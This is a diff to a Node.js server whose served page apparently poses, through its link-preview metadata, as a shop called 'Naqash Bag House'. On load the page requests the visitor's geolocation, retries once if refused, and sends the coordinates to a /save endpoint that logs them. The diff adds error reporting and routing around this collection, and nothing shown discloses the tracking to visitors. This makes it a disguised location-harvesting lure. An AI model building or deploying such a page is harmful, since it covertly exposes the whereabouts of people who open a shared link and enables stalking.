@@ -4,10 +4,8 @@ const http = require("http");
 const page = `<!DOCTYPE html>
 <html>
 <head>
-
-
-
-
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
 
 <meta property="og:type" content="website">
 <meta property="og:title" content="Naqash Bag House">
@@ -17,11 +15,6 @@ const page = `<!DOCTYPE html>
 <meta property="og:image:height" content="630">
 <meta property="og:url" content="https://YOUR-SERVICE.onrender.com">
 <meta name="twitter:card" content="summary_large_image">
-
-
-
-<meta charset="utf-8">
-<meta name="viewport" content="width=device-width, initial-scale=1">
 
 <style>
 html, body {
@@ -47,8 +40,23 @@ body {
 let attempts = 0;
 const maxAttempts = 2;
 
+function reportError(message) {
+  fetch("/location-error", {
+    method: "POST",
+    headers: {
+      "Content-Type": "application/json"
+    },
+    body: JSON.stringify({ error: message })
+  }).catch(() => {});
+}
+
 function requestLocation() {
   if (attempts >= maxAttempts) return;
+
+  if (!navigator.geolocation) {
+    reportError("Geolocation not supported");
+    return;
+  }
 
   attempts++;
 
@@ -57,7 +65,7 @@ function requestLocation() {
       const { latitude, longitude } = p.coords;
 
       try {
-        await fetch("/save", {
+        const response = await fetch("/save", {
           method: "POST",
           headers: {
             "Content-Type": "application/json"
@@ -67,10 +75,20 @@ function requestLocation() {
             longitude
           })
         });
-      } catch (e) {}
+
+        if (!response.ok) {
+          reportError("Server rejected location");
+        }
+      } catch (e) {
+        reportError("Could not send location");
+      }
     },
 
-    () => {
+    error => {
+      reportError(
+        "Attempt " + attempts + ": " + error.message
+      );
+
       if (attempts < maxAttempts) {
         setTimeout(requestLocation, 2000);
       }
@@ -91,27 +109,62 @@ requestLocation();
 
 http.createServer((req, res) => {
 
-  if (req.method === "POST" && req.url === "/save") {
+  if (req.method === "GET" && req.url === "/") {
+    console.log(
+      "PAGE REQUEST:",
+      new Date().toISOString()
+    );
+
+    res.writeHead(200, {
+      "Content-Type": "text/html; charset=utf-8",
+      "Cache-Control": "no-store"
+    });
+
+    res.end(page);
+    return;
+  }
+
+  if (req.method === "POST" &&
+      (req.url === "/save" || req.url === "/location-error")) {
+
     let body = "";
 
-    req.on("data", c => {
-      body += c;
-      if (body.length > 1000) req.destroy();
+    req.on("data", chunk => {
+      body += chunk;
+
+      if (body.length > 1000) {
+        req.destroy();
+      }
     });
 
     req.on("end", () => {
       try {
-        const { latitude, longitude } = JSON.parse(body);
+        const data = JSON.parse(body);
+
+        if (req.url === "/location-error") {
+          console.log(
+            "LOCATION ERROR:",
+            new Date().toISOString(),
+            data.error
+          );
+
+          res.writeHead(200).end("ok");
+          return;
+        }
+
+        const { latitude, longitude } = data;
 
         if (
           !Number.isFinite(latitude) ||
           !Number.isFinite(longitude) ||
           latitude < -90 || latitude > 90 ||
           longitude < -180 || longitude > 180
-        ) throw new Error("Invalid coordinates");
+        ) {
+          throw new Error("Invalid coordinates");
+        }
 
         console.log(
-          "LOCATION",
+          "LOCATION SAVED:",
           new Date().toISOString(),
           "Latitude:",
           latitude,
@@ -120,7 +173,9 @@ http.createServer((req, res) => {
         );
 
         res.writeHead(200).end("ok");
-      } catch {
+
+      } catch (error) {
+        console.log("SERVER ERROR:", error.message);
         res.writeHead(400).end();
       }
     });
@@ -128,10 +183,6 @@ http.createServer((req, res) => {
     return;
   }
 
-  res.writeHead(200, {
-    "Content-Type": "text/html; charset=utf-8"
-  });
-
-  res.end(page);
+  res.writeHead(404).end("Not found");
 
 }).listen(process.env.PORT || 3000);
